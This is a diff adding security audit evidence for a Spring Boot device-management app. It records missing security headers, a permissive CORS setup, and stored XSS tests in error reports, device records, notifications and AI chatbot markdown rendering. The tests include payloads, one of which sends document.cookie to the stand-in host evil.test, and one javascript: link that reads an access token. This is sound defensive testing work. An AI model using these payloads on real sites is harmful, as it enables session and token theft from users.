@@ -1,0 +1,65 @@
+====================================================================
+[BEFORE] TASK 3 SECURITY AUDIT EVIDENCE - THIETBI247 SPRING BOOT
+Timestamp: 2026-12-10T17:15:54.450374400
+Branch: feat/thuong-xss-ui-report (Unmodified Baseline)
+====================================================================
+
+--- [BEFORE-1] HTTP RESPONSE HEADERS (GET /api/admin/device) ---
+HTTP Status: 200
+  Vary: [Origin, Access-Control-Request-Method, Access-Control-Request-Headers]
+  Content-Type: [application/json]
+  X-Content-Type-Options: [nosniff]
+  X-XSS-Protection: [0]
+  Cache-Control: [no-cache, no-store, max-age=0, must-revalidate]
+  Pragma: [no-cache]
+  Expires: [0]
+  X-Frame-Options: [DENY]
+  Content-Security-Policy present?: false
+  Referrer-Policy present?: false
+  Permissions-Policy present?: false
+
+--- [BEFORE-2] CORS PREFLIGHT HEADERS (OPTIONS /api/admin/device) ---
+HTTP Status: 200
+  Vary: [Origin, Access-Control-Request-Method, Access-Control-Request-Headers]
+  Access-Control-Allow-Origin: [http://localhost:5173]
+  Access-Control-Allow-Methods: [GET,POST,PUT,DELETE,OPTIONS]
+  Access-Control-Allow-Headers: [X-Custom-Attacker-Header, Authorization]
+  Access-Control-Expose-Headers: [Authorization]
+  Access-Control-Allow-Credentials: [true]
+  X-Content-Type-Options: [nosniff]
+  X-XSS-Protection: [0]
+  Cache-Control: [no-cache, no-store, max-age=0, must-revalidate]
+  Pragma: [no-cache]
+  Expires: [0]
+  X-Frame-Options: [DENY]
+
+--- [BEFORE-3] STORED XSS IN ERROR REPORT (POST /api/admin/error_report) ---
+Request Payload: {"requestBorrow_id":"6dd6e127-25aa-4802-886e-63feef640d5a","description":"Man hinh nhap nhay <script>alert('STORED_XSS_REPORT')</script><img src=x onerror=fetch('http://evil.test/?c='+document.cookie)>"}
+HTTP Status: 201
+Response Body: {"code":1000,"message":"Error report created successfully","status":"CREATED","data":{"id":"a25fec2e-97f0-4219-8d49-fb27df1ffb17","description":"Man hinh nhap nhay <script>alert('STORED_XSS_REPORT')</script><img src=x onerror=fetch('http://evil.test/?c='+document.cookie)>","errorDate":"17:15:56 10/12/2026","device":"MacBook Pro <img src=x onerror=alert('XSS_DEVICE')>","image":"javascript:alert('XSS_IMG')","status":"PENDING","technician":"","taskStatus":"","technicianNote":""},"timestamp":"17:15:56 10-12-2026"}
+Persisted DB Value (error_report.description): Man hinh nhap nhay <script>alert('STORED_XSS_REPORT')</script><img src=x onerror=fetch('http://evil.test/?c='+document.cookie)>
+Contains raw <script> tag in DB?: true
+Contains raw onerror handler in DB?: true
+
+--- [BEFORE-4] CHATBOT COMMONMARK -> HTML -> dangerouslySetInnerHTML XSS ---
+AI Raw Markdown Output:
+Huong dan kiem tra:
+
+<img src=x onerror="alert('XSS_CHATBOT_EXECUTED')">
+
+[Bam vao day de sua loi](javascript:alert(localStorage.getItem('accessToken')))
+ChatAIService Rendered HTML (returned to ChatBotWidget.jsx line 134):
+<p>Huong dan kiem tra:</p>
+<img src=x onerror="alert('XSS_CHATBOT_EXECUTED')">
+<p><a href="javascript:alert(localStorage.getItem('accessToken'))">Bam vao day de sua loi</a></p>
+
+Contains unescaped <img onerror=...>?: true
+Contains executable javascript: URI?: true
+
+--- [BEFORE-5] NOTIFICATION & DEVICE API STORED PAYLOADS ---
+GET /api/admin/notification/myinfo Status: 200
+Notification Response: {"code":1000,"message":"Get notification successfully","status":"OK","data":[{"id":"ed9dd45d-2740-4072-bd5d-aab47e8b06de","content":"Phê duyệt mượn thiết bị: APPROVED","notificationDate":"2026-12-10T17:15:56.275266","user":{"id":"72406815-68ee-4678-a6f8-cba5c46d5a92","userName":"admin","email":"admin@gmail.com","phone":"028349234","address":"Đà Nẵng","room":101,"roles":null},"approval":{"id":"74c14e7e-fcd9-4194-bb65-6bbe9de0087e","status":"APPROVED","type":"REQUEST_BORROW","requestDate":"2026-12-10T17:15:55.942796","approveDate":"2026-12-10T17:15:56.271726","requestBorrowId":"6dd6e127-25aa-4802-886e-63feef640d5a","device":{"id":"61e5243d-f8be-4832-84cc-186d208fffc0","productName":"MacBook Pro <img src=x onerror=alert('XSS_DEVICE')>","status":"AVAILABLE","image":"javascript:alert('XSS_IMG')","quantity":5,"description":"<script>alert('XSS_DESC')</script> May bi nong","categoryId":"Laptop"}},"read":true}],"timestamp":"17:15:58 10-12-2026"}
+
+--- [BEFORE-6] ACTUATOR ENDPOINT CHECK (GET /actuator/health) ---
+HTTP Status (authenticated): 404
+
